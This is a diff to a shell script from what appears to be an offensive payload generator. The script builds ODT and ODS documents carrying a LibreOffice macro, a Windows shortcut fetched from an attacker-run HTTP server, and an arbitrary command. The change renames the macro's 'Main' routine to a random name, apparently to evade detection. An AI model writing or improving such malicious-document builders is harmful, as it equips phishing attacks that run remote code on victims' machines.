@@ -210,7 +210,9 @@ generate_odt() {
     else
         attachment="output.odt"
     fi
-    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
+    random_main_name="Main$RANDOM"
+    sed -i "s/Main/$random_main_name/g" content.xml
+    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd" "$random_main_name"
 
 }
 
@@ -223,12 +225,15 @@ generate_ods() {
     cp $SCRIPTDIR/../xml/script-lc.xml .    
     sed -E -i 's/opendocument\.text/opendocument\.spreadsheet/g' manifest.xml
     generate_windows_shortcut
+    random_number=$RANDOM
     if [[ ! -z "$payload_options" ]] && [[ "$payload_options" == "random_file" ]]; then
-        attachment="output_$RANDOM.ods"
+        attachment="output_$random_number.ods"
     else
         attachment="output.ods"
     fi
-    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd"
+    random_main_name="Main$random_number"
+    sed -i "s/Main/$random_main_name/g" content.xml
+    python3 generate_od.py "$attachment" "http://$http_ip:$http_port/shortcuts/$shortcut_name" "$cmd" "$random_main_name"
 
 }
 
